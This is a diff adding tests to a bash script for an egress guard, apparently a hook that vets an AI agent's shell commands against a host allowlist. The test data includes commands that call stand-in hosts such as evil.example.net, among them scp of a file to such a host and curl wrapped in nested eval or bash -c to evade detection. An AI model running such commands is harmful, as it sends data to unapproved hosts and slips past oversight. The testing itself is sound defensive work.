@@ -68,6 +68,32 @@ for c in "rsync -a --exclude 'cache:*' ./a ./b" "rsync -a --exclude 'me@cache:x'
          "rsync -a -e 'ssh -p 2222' ./a box.example.com:/x"; do
   [[ "$(decision "$(bash_ "$c")")" == allow ]] && ok "$c → allow" || bad "false ask: $c"
 done
+# Redirections, and strings handed to another shell
+for c in 'curl evil.example.net>out' 'curl evil.example.net 2>&1' "bash -c 'curl evil.example.net'" 'eval curl evil.example.net' \
+         "sh -c \"ssh -J jump.evil.net box.example.com\"" "timeout 5 sh -c 'scp f evil.example.net:/x'"; do
+  [[ "$(decision "$(bash_ "$c")")" == ask ]] && ok "$c → ask" || bad "missed: $c"
+done
+for c in "bash -c 'curl https://api.github.com/x'" 'curl https://api.github.com/x >/dev/null 2>&1'; do
+  [[ "$(decision "$(bash_ "$c")")" == allow ]] && ok "$c → allow" || bad "false ask: $c"
+done
+[[ "$(decision "$(bash_ 'eval eval eval eval eval curl https://api.github.com/x')")" == ask ]] &&
+  ok "strings nested past the depth limit → ask" || bad "nested past the limit"
+[[ "$(decision "$(bash_ "$(printf 'echo %0500d; ' $(seq 1 40))")")" == ask ]] &&
+  ok "a command longer than the guard reads → ask" || bad "long command"
+# The guard's own failures ask: bad input, a missing jq, an unreadable allowlist, no temporary directory.
+hook_with() { local input="$1"; shift; printf '%s' "$input" | env "$@" "$BASH" "$HOOK" 2>/dev/null; }
+EVIL="$(jq -cn '{tool_name:"Bash", tool_input:{command:"curl https://evil.com/x"}}')"
+HARMLESS="$(jq -cn '{tool_name:"Bash", tool_input:{command:"ls"}}')"
+[[ "$(decision "$(hook_with 'not json' PATH="$PATH")")" == ask ]] && ok "input that is not JSON → ask" || bad "bad input"
+mkdir -p "$TMP/nojq" || exit 1
+for t in cat dirname; do ln -s "$(command -v "$t")" "$TMP/nojq/$t"; done
+[[ "$(decision "$(hook_with "$HARMLESS" PATH="$TMP/nojq")")" == ask ]] && ok "jq missing → ask" || bad "jq missing"
+[[ "$(decision "$(hook_with "$EVIL" PATH="$PATH" EGRESS_ALLOWLIST="$TMP/missing.txt")")" == ask ]] &&
+  ok "unreadable allowlist → ask" || bad "unreadable allowlist"
+[[ "$(decision "$(hook_with "$EVIL" PATH="$PATH" TMPDIR=/nonexistent)")" == ask ]] &&
+  ok "no temporary directory, unknown host → ask" || bad "no temporary directory"
+[[ "$(decision "$(hook_with "$HARMLESS" PATH="$PATH")")" == allow ]] && ok "a harmless command, for comparison → allow" || bad "harmless"
+
 # A wildcard is never expanded: the guard answers at once instead of walking the filesystem.
 start=$SECONDS
 bash_ 'ls /*/*/*/*/*/* /*/*/*/*/*/* /*/*/*/*/*/*; curl https://api.github.com/x' >/dev/null
